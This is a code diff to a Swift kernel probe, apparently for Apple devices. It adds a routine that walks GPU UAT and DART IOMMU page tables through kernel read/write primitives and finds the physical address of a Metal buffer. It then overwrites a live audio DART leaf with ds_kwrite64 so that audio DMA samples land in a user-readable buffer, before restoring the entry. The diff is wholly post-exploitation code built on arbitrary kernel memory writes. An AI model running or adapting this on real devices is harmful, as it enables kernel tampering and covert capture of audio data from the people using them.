@@ -207,6 +207,16 @@ final class AGXUATProbe {
         let slide = laramgr.shared.kernslide != 0 ? laramgr.shared.kernslide : ds_get_kernel_slide()
         emit(String(format: "kernbase=0x%llx slide=0x%llx", kernbase, slide))
 
+        if step == 10 {
+            guard setupMetalRetarget() else {
+                emit("FOCUS: done")
+                return
+            }
+            focusedDARTWalk(true)
+            emit("FOCUS: done")
+            return
+        }
+
         if step == 9 {
             focusedDARTWalk(true)
             emit("FOCUS: done")
@@ -2329,7 +2339,12 @@ final class AGXUATProbe {
     private var dartGSize: UInt64 = 0
     private var dartLastRunPa: UInt64 = 0
     private var dartRunDumps = 0
-    private var dartSamples: [(pa: UInt64, va: UInt64, words: [UInt64])] = []
+    private var dartSamples: [(ea: UInt64, e: UInt64, pa: UInt64, va: UInt64, words: [UInt64])] = []
+    private var dartChanged: [(ea: UInt64, e: UInt64, pa: UInt64)] = []
+    private var dartRetarget = false
+    private var dartRetargetPA: UInt64 = 0
+    private var metalBuf: MTLBuffer?
+    private let metalMarker: UInt32 = 0x4d45_5441
 
     /// Focused DART map walk: per-SID root -> L1 -> L2 -> L3 leaves, using the
     /// allocator's own index shifts (33,22,11,0) and the kernel aperture table
@@ -2392,6 +2407,7 @@ final class AGXUATProbe {
         dartWalkInternal = 0
         dartWalkLeavesAP = 0
         dartSamples.removeAll()
+        dartChanged.removeAll()
         var sid = 0
         while sid < 3 {
             let st = ds_kreadptr(alloc &+ 0x1e0 &+ UInt64(sid) &* 8)
@@ -2405,6 +2421,123 @@ final class AGXUATProbe {
         }
         emit("DARTW: done budget=\(dartWalkBudget) leaves=\(dartWalkLeaves) sampled=\(dartSamples.count)")
         if dumpAP { sampleDartActivity() }
+        if dartRetarget { performRetarget() }
+    }
+
+    /// Allocate a shared Metal buffer, touch it on the GPU, and resolve its PA
+    /// by walking the UAT contexts. The PA is accepted only if the page's
+    /// first qword equals the buffer marker through the aperture table.
+    private func setupMetalRetarget() -> Bool {
+        guard let dev = MTLCreateSystemDefaultDevice(),
+              let queue = dev.makeCommandQueue() else {
+            emit("RETGT: no Metal device/queue")
+            return false
+        }
+        guard let lib = try? dev.makeLibrary(URL: URL(fileURLWithPath: metallibPath())),
+              let fn = lib.makeFunction(name: "agxuat_touch"),
+              let pso = try? dev.makeComputePipelineState(function: fn) else {
+            emit("RETGT: no agxuat_touch pipeline")
+            return false
+        }
+        guard let buf = makeBuffer(dev: dev, marker: metalMarker),
+              touch(buf, value: metalMarker, queue: queue, pso: pso) else {
+            emit("RETGT: buffer/touch failed")
+            return false
+        }
+        metalBuf = buf
+        let va = buf.gpuAddress
+        let markerQ = UInt64(metalMarker) | (UInt64(metalMarker) << 32)
+        guard let pa = resolveMetalPA(va: va, markerQ: markerQ) else {
+            emit(String(format: "RETGT: could not resolve PA for va=0x%llx", va))
+            return false
+        }
+        dartRetargetPA = pa
+        dartRetarget = true
+        emit(String(format: "RETGT: buffer va=0x%llx pa=0x%llx", va, pa))
+        return true
+    }
+
+    private func resolveMetalPA(va: UInt64, markerQ: UInt64) -> UInt64? {
+        let slide = ds_get_kernel_slide()
+        let ranges = uatRanges()
+        let tb = safeKread(K.uatRegionGlobals &+ slide &+ 0x10) ?? 0
+        guard tb != 0, ds_isvalid(tb) else {
+            emit("RETGT: no TTBAT")
+            return nil
+        }
+        let pc = (va >> 36) & 7
+        let pd = (va >> 25) & 0x7ff
+        let pt = (va >> 14) & 0x7ff
+        var ctx = 0
+        while ctx < 64 {
+            let t0 = safeKread(tb &+ UInt64(ctx * 16)) ?? 0
+            if t0 != 0, (t0 & 1) != 0 {
+                let base0 = t0 & 0x0000_ffff_ffff_fffe
+                if let l1 = pa2va(base0, ranges) {
+                    let l1e = safeKread(l1 &+ pc &* 8) ?? 0
+                    if (l1e & 1) != 0 {
+                        let pa1 = l1e & 0x0000_ffff_ffff_c000
+                        if let l2 = pa2va(pa1, ranges) {
+                            let l2e = safeKread(l2 &+ pd &* 8) ?? 0
+                            if (l2e & 1) != 0 {
+                                let pa2 = l2e & 0x0000_ffff_ffff_c000
+                                if let l3 = pa2va(pa2, ranges) {
+                                    let pte = safeKread(l3 &+ pt &* 8) ?? 0
+                                    if (pte & 1) != 0 {
+                                        let pa = pte & 0x0000_ffff_ffff_c000
+                                        if let pav = pa2va(pa, ranges),
+                                           (safeKread(pav) ?? 0) == markerQ {
+                                            emit(String(format: "RETGT: ctx%d verified va=0x%llx pa=0x%llx",
+                                                        ctx, va, pa))
+                                            return pa
+                                        }
+                                    }
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+            ctx += 1
+        }
+        emit("RETGT: marker not found in any UAT context")
+        return nil
+    }
+
+    /// Retarget one live audio leaf at the Metal buffer's PA, watch the buffer
+    /// for DMA-written samples, then restore the original entry.
+    private func performRetarget() {
+        guard let buf = metalBuf, dartRetargetPA != 0 else {
+            emit("RETGT: not armed")
+            return
+        }
+        guard let ch = dartChanged.first else {
+            emit("RETGT: no live leaf found (nothing changed)")
+            return
+        }
+        let mask: UInt64 = 0x3F_FFFF_FC00
+        let newE = (ch.e & ~mask) | ((dartRetargetPA >> 4) & mask)
+        emit(String(format: "RETGT: leaf ea=0x%llx pa=0x%llx entry 0x%llx -> 0x%llx (dstPA=0x%llx)",
+                    ch.ea, ch.pa, ch.e, newE, dartRetargetPA))
+        let markerQ = UInt64(metalMarker) | (UInt64(metalMarker) << 32)
+        ds_kwrite64(ch.ea, newE)
+        Thread.sleep(forTimeInterval: 1.0)
+        let words = buf.contents().bindMemory(to: UInt64.self,
+                                              capacity: Int(K.pageSize) / 8)
+        var changed = 0
+        var first: UInt64 = 0
+        var i = 0
+        while i < Int(K.pageSize) / 8 {
+            if words[i] != markerQ {
+                if changed == 0 { first = words[i] }
+                changed += 1
+            }
+            i += 1
+        }
+        emit(String(format: "RETGT: after 1s dst changed=%d/%d first=0x%llx",
+                    changed, Int(K.pageSize) / 8, first))
+        ds_kwrite64(ch.ea, ch.e)
+        emit("RETGT: restored original entry")
     }
 
     private func readWords(_ va: UInt64, _ n: Int) -> [UInt64]? {
@@ -2439,6 +2572,11 @@ final class AGXUATProbe {
                         emit(String(format: "DARTLIVE: r%d pa=0x%llx va=0x%llx q%d 0x%llx -> 0x%llx",
                                     round, dartSamples[i].pa, dartSamples[i].va, d,
                                     old[min(d, 7)], w[min(d, 7)]))
+                        if dartChanged.count < 8 {
+                            dartChanged.append((dartSamples[i].ea,
+                                                dartSamples[i].e,
+                                                dartSamples[i].pa))
+                        }
                         dartSamples[i].words = w
                         changed += 1
                     }
@@ -2469,7 +2607,7 @@ final class AGXUATProbe {
                     if dartDumpAP, let v = pa2va(pa, ranges) {
                         mapped = v
                         if dartSamples.count < 4096, let w = readWords(v, 8) {
-                            dartSamples.append((pa, v, w))
+                            dartSamples.append((ea, e, pa, v, w))
                         }
                         if pa != dartLastRunPa &+ 0x4000, dartRunDumps < 12 {
                             safeWords(v, 0x40, label: "DARTB sid\(sid) pa=0x\(String(pa, radix: 16))")
